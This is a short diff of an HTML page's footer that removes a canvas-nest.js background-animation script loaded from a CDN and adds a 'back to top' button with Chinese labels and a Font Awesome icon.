-    <script type="text/javascript" color="173,174,173" opacity='1' zIndex="-2" count="99" src="//cdn.bootcss.com/canvas-nest.js/1.0.0/canvas-nest.min.js"></script>
+
+    <button id="back-to-top" type="button" title="回到顶部" aria-label="回到顶部">
+        <i class="fa fa-angle-up" aria-hidden="true"></i>
+    </button>
 </body>
 </html>
